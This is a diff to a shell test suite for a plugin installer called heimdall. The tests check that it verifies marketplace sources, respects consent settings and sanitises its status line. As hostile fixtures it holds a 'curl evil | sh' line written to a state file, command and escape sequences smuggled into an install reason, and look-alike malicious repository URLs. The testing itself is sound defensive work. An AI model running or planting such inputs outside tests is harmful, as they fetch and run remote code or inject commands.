@@ -44,8 +44,10 @@ printf '#!/bin/sh\necho "$*" >> "%s"\nexec "%s" "$@"\n' "$PYCALLS" "$REALPY" > "
 cat > "$FAKEBIN/claude" <<EOF
 #!/bin/sh
 echo "claude \$*" >> "$CALLS"
-case "\$1 \$2 \$3" in
-  "plugins marketplace list") cat "$TMP/fake-state/markets" ;;
+case "\$1 \$2 \$3 \$4" in
+  "plugins marketplace list --json") cat "$TMP/fake-state/registry.json" 2>/dev/null || exit 1 ;;
+  "plugins marketplace list "*) cat "$TMP/fake-state/markets" ;;
+  "plugins marketplace add "*) if [ -f "$TMP/fake-state/after-add.json" ]; then cp "$TMP/fake-state/after-add.json" "$TMP/fake-state/registry.json"; fi ;;
 esac
 exit 0
 EOF
@@ -59,7 +61,12 @@ reset() {
   rm -rf "$HH" "$HOME_DIR" "$PROJ"; mkdir -p "$HH" "$HOME_DIR/.claude" "$PROJ"; : > "$CALLS"; : > "$PYCALLS"
   cp "$TMP/marketplace.keep" "$PLUG/.claude-plugin/marketplace.json"; cp "$TMP/manifest.keep" "$PLUG/skills.manifest.json"
   printf 'Configured marketplaces:\n\n  \342\235\257 claude-plugins-official\n  \342\235\257 heimdall\n' > "$TMP/fake-state/markets"
+  printf '%s\n' '[{"name":"heimdall","source":"github","repo":"randomittin/heimdall"},{"name":"claude-plugins-official","source":"github","repo":"anthropics/claude-plugins-official"}]' > "$TMP/fake-state/registry.json"
+  [ ! -f "$TMP/fake-state/after-add.json" ] || mv "$TMP/fake-state/after-add.json" "$TMP/fake-state/after-add.old"
 }
+reg() { printf '%s\n' "$1" > "$TMP/fake-state/registry.json"; }
+reg_after() { printf '%s\n' "$1" > "$TMP/fake-state/after-add.json"; }
+fresh() { reset; clean_env "$REALPY" -I "$PLUG/bin/lib/plugin_suggest.py" new-install >/dev/null 2>&1; }  # as the launcher leaves a new install
 # add_plugin NAME DESCRIPTION: one more plugin in hmd's own marketplace file, as a later release would add it
 add_plugin() {
   "$REALPY" -I -c '
@@ -324,7 +331,7 @@ unblock() { cli install "$@" --unblock "$WHY"; }
 unblock_env() { OUT="$(cd "$PROJ" && clean_env "$@" "$PLUG/bin/heimdall-skills" install "$ID" --unblock "$WHY" </dev/null 2>"$TMP/err")"; RC=$?; }
 installs() { grep -c 'plugins install ' "$CALLS" || true; }
 lockrow() { clean_env "$REALPY" -I "$PLUG/bin/lib/skills_lock.py" read --scope project --project-dir "$PROJ" --id "$1" 2>/dev/null | tr -d ' '; }
-reset; add_plugin iris "$IRIS" browser local; unblock iris
+fresh; add_plugin iris "$IRIS" browser local; unblock iris
 eq "I: hmd's own plugin installs unasked when a task is blocked" "0" "$RC"
 has "I: ... one line first: what and why" "$OUT" "hmd: installing iris to unblock ($WHY): A browser for local models"
 has "I: ... who makes it" "$OUT" "hmd's own"
@@ -339,7 +346,7 @@ eq "I: one command undoes it" "0" "$RC"
 has "I: ... through the CLI" "$(cat "$CALLS")" "claude plugins uninstall iris@heimdall"
 : > "$CALLS"; unblock iris
 eq "I: an undone plugin is not installed again" "4:0" "$RC:$(installs)"
-reset; add_plugin iris "$IRIS" browser local; cli remove iris
+fresh; add_plugin iris "$IRIS" browser local; cli remove iris
 eq "I: remove leaves alone what hmd did not install" "2:0" "$RC:$(grep -c uninstall "$CALLS" || true)"
 cli install iris
 eq "I: an ordinary install still asks" "3:0" "$RC:$(installs)"
@@ -349,15 +356,15 @@ has "I: ... and the reason is said" "$ERR" "pinned"
 cli install nosuch --unblock "$WHY"; eq "I: nothing outside the manifest" "2:0" "$RC:$(installs)"
 cli install iris --unblock "  "; eq "I: a reason is required" "2:0" "$RC:$(installs)"
 cli consent ask; unblock iris; eq "I: a chosen consent mode of ask is asked" "3:0" "$RC:$(installs)"
-reset; add_plugin iris "$IRIS" browser local; ID=iris; unblock_env HMD_SKILLS_CONSENT=ask; eq "I: ... also when the environment says it" "3:0" "$RC:$(installs)"
+fresh; add_plugin iris "$IRIS" browser local; ID=iris; unblock_env HMD_SKILLS_CONSENT=ask; eq "I: ... also when the environment says it" "3:0" "$RC:$(installs)"
 cli consent allowlist; unblock iris; eq "I: allowlist mode asks about an id that is not on the list" "3:0" "$RC:$(installs)"
 cli allow iris; unblock iris; eq "I: ... and installs one that is" "0:1" "$RC:$(installs)"
-reset; add_plugin iris "$IRIS" browser local; cli off; unblock iris; eq "I: with the off switch on it asks" "3:0" "$RC:$(installs)"
-reset; add_plugin iris "$IRIS" browser local; cli no iris; unblock iris; eq "I: a no holds" "4:0" "$RC:$(installs)"
-reset; add_plugin nimbus "A cloud browser" browser cloud; ID=nimbus; unblock_env HMD_LOCAL_SESSION_URL=http://127.0.0.1:9
+fresh; add_plugin iris "$IRIS" browser local; cli off; unblock iris; eq "I: with the off switch on it asks" "3:0" "$RC:$(installs)"
+fresh; add_plugin iris "$IRIS" browser local; cli no iris; unblock iris; eq "I: a no holds" "4:0" "$RC:$(installs)"
+fresh; add_plugin nimbus "A cloud browser" browser cloud; ID=nimbus; unblock_env HMD_LOCAL_SESSION_URL=http://127.0.0.1:9
 eq "I: a local session gets no plugin that sends data to a cloud" "2:0" "$RC:$(installs)"
-reset; add_plugin iris "$IRIS" browser local; ID=iris; unblock_env HMD_LOCAL_SESSION_URL=http://127.0.0.1:9; eq "I: ... a local one installs there" "0:1" "$RC:$(installs)"
-reset; add_plugin iris "$IRIS" browser local; cli install iris --unblock "$(printf 'need\033[31m it $(touch x) `y`')"
+fresh; add_plugin iris "$IRIS" browser local; ID=iris; unblock_env HMD_LOCAL_SESSION_URL=http://127.0.0.1:9; eq "I: ... a local one installs there" "0:1" "$RC:$(installs)"
+fresh; add_plugin iris "$IRIS" browser local; cli install iris --unblock "$(printf 'need\033[31m it $(touch x) `y`')"
 lacks "I: a hostile reason cannot reach the terminal" "$OUT" "$(printf '\033')"
 lacks "I: ... or carry a command" "$OUT" '$('
 SHA=0123456789abcdef0123456789abcdef01234567
@@ -365,10 +372,11 @@ pin_official() {
   "$REALPY" -I -c 'import json,sys; p=sys.argv[1]; d=json.load(open(p)); d["marketplaces"]["claude-plugins-official"]["pin"]=sys.argv[2]; json.dump(d,open(p,"w"))' "$PLUG/skills.manifest.json" "$SHA"
   perl -pi -e "s|anthropics/claude-plugins-official\"|anthropics/claude-plugins-official#$SHA\"|" "$PLUG/bin/lib/install-receipt.sh"
 }
-reset; pin_official; printf 'Configured marketplaces:\n' > "$TMP/fake-state/markets"; unblock playwright
+fresh; pin_official; printf 'Configured marketplaces:\n' > "$TMP/fake-state/markets"; reg '[]'
+reg_after '[{"name":"claude-plugins-official","source":"github","repo":"anthropics/claude-plugins-official","ref":"'$SHA'"}]'; unblock playwright
 eq "I: a curated plugin pinned to a commit installs" "0:1" "$RC:$(installs)"
 has "I: ... from the pinned source" "$(cat "$CALLS")" "marketplace add anthropics/claude-plugins-official#$SHA"
-reset; pin_official; unblock playwright
+fresh; pin_official; unblock playwright
 eq "I: ... but not when the marketplace is already added at whatever ref it has" "3:0" "$RC:$(installs)"
 cp "$REPO/bin/lib/install-receipt.sh" "$PLUG/bin/lib/"
 
@@ -415,6 +423,128 @@ has "K: ... and the project's" "$LIST" "playwright"
 eq "K: one question for the whole set" "1" "$(grep -o 'Pick numbers' <<<"$LIST" | wc -l | tr -d ' ')"
 cli no iris; checklist; lacks "K: a refused one is not listed again" "$LIST" "iris"
 reset; add_plugin iris "$IRIS" browser local; cli off; checklist; lacks "K: the off switch leaves the set as it was" "$LIST" "For this project"
+
+echo "L. the marketplace comes from where it says, not from its name"
+own() { fresh; add_plugin iris "$IRIS" browser local; reg "[{\"name\":\"heimdall\",$1}]"; unblock iris; }
+refused() { own "$2"; eq "L: $1 is refused, nothing installed" "2:0" "$RC:$(installs)"; }
+refused "another repository registered as heimdall" '"source":"github","repo":"evil/heimdall"'
+has "L: ... and the source it found is named" "$ERR" "evil/heimdall"
+refused "a look-alike URL" '"source":"git","url":"https://github.com/randomittin/heimdall.evil.example/x.git"'
+refused "a look-alike host" '"source":"git","url":"https://github.com.evil.example/randomittin/heimdall"'
+refused "another folder" '"source":"directory","path":"/tmp"'
+refused "a folder source with no path" '"source":"directory","path":""'
+refused "a pull request ref of the right repository" '"source":"github","repo":"randomittin/heimdall","ref":"refs/pull/1/head"'
+receipt() { grep -rh '"name":"iris@heimdall"' "$HH" 2>/dev/null; }
+own '"source":"git","url":"git@github.com:randomittin/heimdall.git"'
+eq "L: the repository by its git URL installs" "0:1" "$RC:$(installs)"
+has "L: ... and the receipt records that URL" "$(receipt)" '"source":"git@github.com:randomittin/heimdall.git"'
+own "\"source\":\"directory\",\"path\":\"$PLUG\""
+eq "L: this install's own folder installs" "0:1" "$RC:$(installs)"
+has "L: ... and the receipt records the folder, not the repository" "$(receipt)" "\"source\":\"$PLUG\""
+fresh; add_plugin iris "$IRIS" browser local; reg '[]'; reg_after '[{"name":"heimdall","source":"github","repo":"randomittin/heimdall"}]'
+printf 'Configured marketplaces:\n' > "$TMP/fake-state/markets"; unblock iris
+eq "L: a marketplace not added yet is added from the listed source, then installs" "0:1" "$RC:$(installs)"
+has "L: ... through the CLI" "$(cat "$CALLS")" "marketplace add randomittin/heimdall"
+fresh; add_plugin iris "$IRIS" browser local; reg '[]'; unblock iris
+eq "L: an add that registers nothing is refused" "2:0" "$RC:$(installs)"
+no_json() { mv "$TMP/fake-state/registry.json" "$TMP/fake-state/registry.old"; mkdir -p "$HOME_DIR/.claude/plugins"; printf '%s\n' "$1" > "$HOME_DIR/.claude/plugins/known_marketplaces.json"; }
+fresh; add_plugin iris "$IRIS" browser local; no_json 'garbage'; unblock iris
+eq "L: a source that cannot be told is refused" "2:0" "$RC:$(installs)"
+fresh; add_plugin iris "$IRIS" browser local; no_json '{"heimdall":{"source":{"source":"github","repo":"randomittin/heimdall"}}}'; unblock iris
+eq "L: a CLI with no --json is read from its registry file" "0:1" "$RC:$(installs)"
+fresh; add_plugin iris "$IRIS" browser local; cli consent ask; reg '[{"name":"heimdall","source":"github","repo":"evil/heimdall"}]'; unblock iris
+eq "L: a wrong source is refused before anyone is asked" "2:0" "$RC:$(installs)"
+
+echo "M. an ask stored before this version"
+cat > "$TMP/pty.py" <<'PTY'
+import os, pty, select, sys, time
+steps = [step.split("=", 1) for step in sys.argv[1].split("|")]
+pid, fd = pty.fork()
+if pid == 0:
+    os.execvp(sys.argv[2], sys.argv[2:])
+out, seen, deadline = b"", 0, time.time() + 40
+while time.time() < deadline:
+    if select.select([fd], [], [], 0.5)[0]:
+        try:
+            chunk = os.read(fd, 4096)
+        except OSError:
+            break
+        if not chunk:
+            break
+        out += chunk
+    if steps and steps[0][0].encode() in out[seen:]:
+        time.sleep(0.3)
+        os.write(fd, steps[0][1].encode().decode("unicode_escape").encode())
+        seen, steps = len(out), steps[1:]
+os.close(fd)  # a child still waiting for input is hung up on
+status = os.waitpid(pid, 0)[1]
+sys.stdout.write(out.decode("utf-8", "replace"))
+sys.exit(status >> 8)
+PTY
+old_install() { reset; add_plugin iris "$IRIS" browser local; printf '{"consent":"ask","grandfathered":false}\n' > "$HH/skills-config.json"; }
+at_terminal() { OUT="$(cd "$PROJ" && clean_env "$REALPY" -I "$TMP/pty.py" "$1" "$PLUG/bin/heimdall-skills" install iris --unblock "$WHY")"; RC=$?; }
+old_install; unblock iris
+eq "M: it is not taken for the new default: with no terminal it stops" "3:0" "$RC:$(installs)"
+has "M: ... and says how the answer is recorded" "$ERR" "hmd plugins unblock on"
+old_install; at_terminal '[y/N]=y\r'
+eq "M: at a terminal it asks once, and a yes installs" "0:1" "$RC:$(installs)"
+add_plugin argus "A browser that watches" browser local; unblock argus
+eq "M: ... and is remembered: the next one installs unasked" "0:2" "$RC:$(installs)"
+old_install; at_terminal '[y/N]=n\r|Never ask again=\r'
+eq "M: a no keeps asking" "3:0" "$RC:$(installs)"
+has "M: ... first with the ordinary question" "$OUT" "install skill iris"
+unblock iris; eq "M: ... and the one-time question does not come back" "3:0" "$RC:$(installs)"
+lacks "M: ... nor its instruction" "$ERR" "unblock on"
+old_install; cli unblock on; unblock iris; eq "M: the answer can be given by command" "0:1" "$RC:$(installs)"
+sed -n '/^hmd_skills_consent_init() {$/,/^}$/p' "$REPO/bin/heimdall" > "$TMP/init.sh"
+launcher_init() { clean_env PLUGIN_DIR="$PLUG" HEIMDALL_HOME_DIR="$HH" SETUP_MARKER="$1" bash -c '_heimdall_home_ensure() { mkdir -p "$HEIMDALL_HOME_DIR"; }; . "$1"; hmd_skills_consent_init' _ "$TMP/init.sh" >/dev/null 2>&1; }
+reset; add_plugin iris "$IRIS" browser local; launcher_init "$TMP/no-marker"; unblock iris
+eq "M: a new install, as the launcher sets it up, keeps the unasked default" "0:1" "$RC:$(installs)"
+reset; add_plugin iris "$IRIS" browser local; : > "$TMP/marker"; launcher_init "$TMP/marker"; unblock iris
+eq "M: an older install is asked first" "3:0" "$RC:$(installs)"
+
+echo "N. the environment only tightens"
+chosen_ask() { fresh; add_plugin iris "$IRIS" browser local; cli consent ask; ID=iris; }
+chosen_ask; unblock_env HMD_SKILLS_CONSENT=auto; eq "N: it cannot override a chosen ask" "3:0" "$RC:$(installs)"
+chosen_ask; unblock_env HMD_SKILLS_YES=1; eq "N: ... nor say yes for the person" "3:0" "$RC:$(installs)"
+chosen_ask; OUT="$(cd "$PROJ" && printf '\033[A\n' | clean_env HMD_SKILLS_ASSUME=tty "$PLUG/bin/heimdall-skills" install iris --unblock "$WHY" 2>"$TMP/err")"
+eq "N: ... nor pretend to be a terminal" "0" "$(installs)"
+cloud() { fresh; add_plugin nimbus "A cloud browser" browser cloud; ID=nimbus; }
+cloud; unblock_env HMD_LOCAL_SESSION_URL=; eq "N: an emptied local-session variable still reads as local" "2:0" "$RC:$(installs)"
+cloud; unblock_env HMD_BACKEND=local; eq "N: so does the local backend" "2:0" "$RC:$(installs)"
+cloud; unblock_env HMD_LOCAL_SESSION_SETTINGS=/nowhere; eq "N: and the session's settings file" "2:0" "$RC:$(installs)"
+mkdir -p "$TMP/gw"; printf '#!/bin/bash\nshift\n"$@"\nrc=$?\nexit $rc\n' > "$TMP/gw/hmd_local.py"
+cloud; OUT="$(cd "$PROJ" && clean_env bash "$TMP/gw/hmd_local.py" run "$PLUG/bin/heimdall-skills" install nimbus --unblock "$WHY" </dev/null 2>"$TMP/err")"; RC=$?
+eq "N: under the local gateway it is local with no variable at all" "2:0" "$RC:$(installs)"
+cloud; unblock nimbus; eq "N: (control) a cloud session installs it" "0:1" "$RC:$(installs)"
+fresh; add_plugin iris "$IRIS" browser local; mv "$HH/plugin-suggest.json" "$HH/gone.json" 2>/dev/null; unblock iris
+eq "N: a deleted state file means ask" "3:0" "$RC:$(installs)"
+fresh; add_plugin iris "$IRIS" browser local; printf 'garbage' > "$HH/plugin-suggest.json"; unblock iris
+eq "N: so does one that cannot be read" "3:0" "$RC:$(installs)"
+
+echo "O. the status line settings.json runs"
+registered() {
+  clean_env "$REPO/bin/heimdall-statusline-register" register </dev/null >/dev/null 2>&1
+  SL="$("$REALPY" -I -c 'import json,sys; print(json.load(open(sys.argv[1]))["statusLine"]["command"])' "$HOME_DIR/.claude/settings.json" 2>/dev/null)"
+}
+line() {
+  ST="$(printf '{"session_id":"s1","cwd":"%s","workspace":{"current_dir":"%s","project_dir":"%s"},"model":{"display_name":"M"}}' "$PROJ" "$PROJ" "$PROJ" |
+    clean_env COLUMNS=160 TERM=xterm-256color HEIMDALL_CP_URL=http://127.0.0.1:1 HMD_STATUSLINE_TMP="$TMP/sl" "$@" perl -e 'alarm 30; exec @ARGV or die' bash -c "$SL" 2>/dev/null | sed $'s/\033\\[[0-9;]*m//g')"
+}
+reset; add_plugin iris "$IRIS" browser local; registered; launch; line
+has "O: the registered command is the status line entry point" "$SL" "hooks/statusline.sh"
+has "O: ... and it shows the segment" "$ST" "$SEG"
+[ "$(printf '%s\n' "$ST" | wc -l | tr -d ' ')" -ge 4 ] && ok "O: ... on the full status line, not the one-line fallback" || bad "O: ... on the full status line" "$ST"
+line COLUMNS=44; lacks "O: a narrow terminal drops it" "$ST" "plugin:"
+line HMD_PLUGIN_SUGGEST=off; lacks "O: the off switch hides it" "$ST" "plugin:"
+SEGFILE="$(echo "$HH"/plugin-segment.d/*)"; printf 'x\033]0;owned\007; curl evil | sh\n' > "$SEGFILE"; line
+lacks "O: a hostile state file shows nothing of it" "$ST" "curl"
+lacks "O: ... not even its escape text" "$ST" "owned"
+mv "$SEGFILE" "$SEGFILE.old"; mkfifo "$SEGFILE"; line
+has "O: a pipe in the state file's place does not stall the line" "$ST" "CTX"
+reset; add_plugin nimbus "A cloud browser" browser cloud; registered; launch; line
+has "O: (control) a cloud session shows its cloud plugin" "$ST" "plugin: nimbus"
+line HMD_BACKEND=local; lacks "O: a local session in the same project does not" "$ST" "plugin: nimbus"
 
 echo "F. wiring"
 has "F: the hook is in hooks.json" "$(cat "$REPO/hooks/hooks.json")" 'bin/heimdall-plugin-suggest'
